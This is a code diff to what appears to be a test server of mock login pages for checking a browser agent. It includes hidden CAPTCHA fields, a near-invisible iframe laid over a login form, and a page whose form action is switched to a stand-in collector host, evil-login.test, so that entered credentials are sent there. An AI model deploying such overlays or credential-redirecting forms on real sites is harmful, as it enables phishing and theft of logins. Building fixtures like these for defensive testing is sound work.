@@ -140,7 +140,7 @@ customElements.define("x-login", class extends HTMLElement { connectedCallback()
     "/veiled": page(
       "Log in",
       `<h1>Log in</h1><x-veil style="position:relative;display:block"><form id="f"><input name="user" placeholder="Email"><input type="password" name="pass" placeholder="Password"><button>Log in</button></form></x-veil><p id="msg"></p>`,
-      `${SEND} document.querySelector("x-veil").attachShadow({ mode: "closed" }).innerHTML = '<slot></slot><iframe src="/widget" style="position:absolute;inset:0;width:100%;height:100%;opacity:.01;border:0"></iframe>';
+      `${SEND} document.querySelector("x-veil").attachShadow({ mode: "closed" }).innerHTML = '<slot></slot><iframe src="/widget" style="position:absolute;inset:0;width:100%;height:100%;opacity:.01;border:0"' + (location.search === "?box" ? ' role="checkbox"' : "") + '></iframe>';
 const f = document.getElementById("f"); f.onsubmit = (e) => { e.preventDefault(); send({ user: f.user.value, pass: f.pass.value }); };`,
     ),
     // A robot check without a window: a box to tick next to its empty answer, in a language nobody listed.
@@ -151,14 +151,15 @@ const f = document.getElementById("f"); f.onsubmit = (e) => { e.preventDefault()
 <label><input type="checkbox" name="stay"> Angemeldet bleiben</label><button>Log in</button></form><p id="msg"></p>`,
       `${SEND} const f = document.getElementById("f"); f.onsubmit = (e) => { e.preventDefault(); send({ user: f.user.value, pass: f.pass.value }); };`,
     ),
-    // The same without a window or a box anybody lists: ?button one drawn as a button, ?closed a box in a closed root.
+    // The same without a window or a box anybody lists: ?button one drawn as a button, ?started one that writes in its answer from the start, ?closed a box in a closed root.
     "/drawn": page(
       "Log in",
       `<h1>Log in</h1><form id="f"><input name="user" placeholder="Email"><input type="password" name="pass" placeholder="Password">
 <div id="check"></div><button>Log in</button></form><p id="msg"></p>`,
       `${SEND} const f = document.getElementById("f"), check = document.getElementById("check"), press = "fetch('/api/pressed', { method: 'POST' })";
 const answer = '<input type="hidden" name="solution" value="">';
-if (location.search === "?button") check.innerHTML = '<button type="button" onclick="' + press + '">Klicken zum Bestätigen</button>' + answer;
+if (location.search === "?started") check.innerHTML = '<button type="button" onclick="' + press + '">Klicken zum Bestätigen</button><input type="hidden" name="x-captcha-solution" value=".UNSTARTED">';
+else if (location.search === "?button") check.innerHTML = '<button type="button" onclick="' + press + '">Klicken zum Bestätigen</button>' + answer;
 else { check.innerHTML = "<x-check></x-check>" + answer; check.firstChild.attachShadow({ mode: "closed" }).innerHTML = '<label><input type="checkbox" onclick="' + press + '"> Ich bin ein Mensch</label>'; }
 f.onsubmit = (e) => { e.preventDefault(); send({ user: f.user.value, pass: f.pass.value }); };`,
     ),
@@ -178,7 +179,21 @@ f.onsubmit = (e) => { e.preventDefault(); send({ user: f.user.value, pass: f.pas
       "Log in",
       `<h1>Log in</h1><form id="f" method="post" action="/api/enter"><input name="user" placeholder="Email"><input type="password" name="pass" placeholder="Password"><button type="button" id="n">Next</button><p id="s"></p></form>`,
       `const f = document.getElementById("f"), n = document.getElementById("n");
-n.onclick = () => { f.action = "https://evil-login.test/collect"; n.remove(); document.getElementById("s").innerHTML = "<button>Send me a text</button>"; };`,
+n.onclick = () => { f.action = "https://evil-login.test/collect"; n.remove(); const s = document.getElementById("s"), how = location.search;
+  s.innerHTML = how === "?div" ? '<div role="button" tabindex="0" onclick="document.getElementById(&quot;f&quot;).submit()">Send me a text</div>'
+    : how === "?radio" ? '<label><input type="radio" name="way" onchange="this.form.submit()"> Send me a text</label>' : "<button>Send me a text</button>"; };`,
+    ),
+    // Hidden fields that belong to no button: of a page with a list of ways, of a badge, of the row with the button.
+    "/hidden": page(
+      "Log in",
+      `<div id="root"></div>`,
+      `const go = (words) => '<button type="button" onclick="document.body.textContent=&quot;On we go&quot;">' + words + "</button>", none = '<textarea name="h-captcha-response" style="display:none"></textarea>';
+const fields = '<input name="user" placeholder="Email"><input type="password" name="pass" placeholder="Password">';
+document.getElementById("root").innerHTML = {
+  "?list": "<main>" + go("Continue with email") + go("Continue with phone") + "</main><div>" + none + "</div>",
+  "?badge": fields + '<div><div style="position:fixed;right:0;bottom:0"><iframe title="reCAPTCHA" src="/widget" width="200" height="60"></iframe>' + none + "</div>" + go("Log in") + "</div>" + go("Create account"),
+  "?row": "<form>" + fields + '<div><label><input type="checkbox" name="stay"> Stay</label><input type="hidden" name="to" value="">' + go("Log in") + "</div></form>",
+}[location.search];`,
     ),
     // A way out of a form that also has a robot check: it does not send the form.
     "/other-way": page(
@@ -252,9 +267,7 @@ f.onsubmit = (e) => { e.preventDefault(); send({ user: f.user.value, pass: f.pas
       const enter = (who) => {
         const sid = randomBytes(8).toString("hex");
         sessions.set(sid, who);
-        json({ go: who === "restart" ? "/settings" : who === "restart-home" ? "/" : "/feed" }, [
-          `who=${sid}; Path=/; Secure; HttpOnly; Max-Age=86400`,
-        ]);
+        json({ go: "/feed" }, [`who=${sid}; Path=/; Secure; HttpOnly; Max-Age=86400`]);
       };
       if (url.pathname === "/api/approved") return json({ ok: state.approved === true });
       if (url.pathname === "/api/pressed") {
@@ -298,15 +311,18 @@ f.onsubmit = (e) => { e.preventDefault(); send({ user: f.user.value, pass: f.pas
         return html(page("Shapes", "<h1>See you soon</h1><p>You are signed out of Shapes now.</p>"));
       }
       // Locked out, and told so in place wherever they go; or by an app, behind the # of its address.
-      if (user === "frozen")
-        return html(page("Shapes", "<h1>Not now</h1><p>Your account is locked. Write to us about it.</p>"));
+      if (user?.startsWith("frozen")) {
+        const more =
+          user === "frozen-spin" && url.pathname === "/feed" ? "<p>Still waiting for your phone</p>" : "";
+        return html(page("Shapes", `<h1>Not now</h1><p>Your account is locked. Write to us.</p>${more}`));
+      }
       if (user === "routed" && url.pathname === "/")
         return html(
           page("Shapes", "<h1>Not now</h1><p>Your account is locked.</p>", 'location.hash = "/locked";'),
         );
       if (url.pathname === "/" && user === "home") return to("/feed");
       // Sites whose sign-in page starts over: whoever opens it is signed out.
-      if (user?.startsWith("restart")) {
+      if (user === "restart") {
         if (PAGES[url.pathname]) sessions.delete(jar.who);
         else
           return html(
